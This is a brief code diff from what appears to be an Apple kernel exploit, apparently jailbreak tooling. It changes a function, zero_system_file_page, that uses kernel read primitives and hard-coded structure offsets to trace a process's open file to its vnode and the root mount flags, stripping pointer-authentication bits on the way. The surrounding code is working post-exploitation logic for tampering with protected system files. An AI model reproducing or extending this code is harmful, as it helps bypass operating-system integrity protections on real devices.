@@ -110,15 +110,15 @@ int zero_system_file_page(const char* path, off_t offset) {
 
     uint64_t proc = proc_self();
     uint64_t fileprocPtrArr = kread64(proc + off_proc_p_fd + off_filedesc_fd_ofiles);
-    fileprocPtrArr = xpaci(fileprocPtrArr);
+    fileprocPtrArr = kptr_strip(fileprocPtrArr);
     uint64_t fileproc = kread64(fileprocPtrArr + (8 * fd));
     uint64_t fp_glob = kread64(fileproc + off_fileproc_fp_glob);
-    fp_glob = xpaci(fp_glob);
+    fp_glob = kptr_strip(fp_glob);
     uint64_t vnode = kread64(fp_glob + off_fileglob_fg_data);
-    vnode = xpaci(vnode);
+    vnode = kptr_strip(vnode);
 
     uint64_t rootvnode_mount = kread64(get_rootvnode() + off_vnode_v_mount);
-    rootvnode_mount = xpaci(rootvnode_mount);
+    rootvnode_mount = kptr_strip(rootvnode_mount);
     uint32_t rootvnode_mnt_flag = kread32(rootvnode_mount + off_mount_mnt_flag);
     uint32_t fg_flag = kread32(fp_glob + off_fileglob_fg_flag);
     uint32_t vnode_writecount = kread32(vnode + off_vnode_v_writecount);
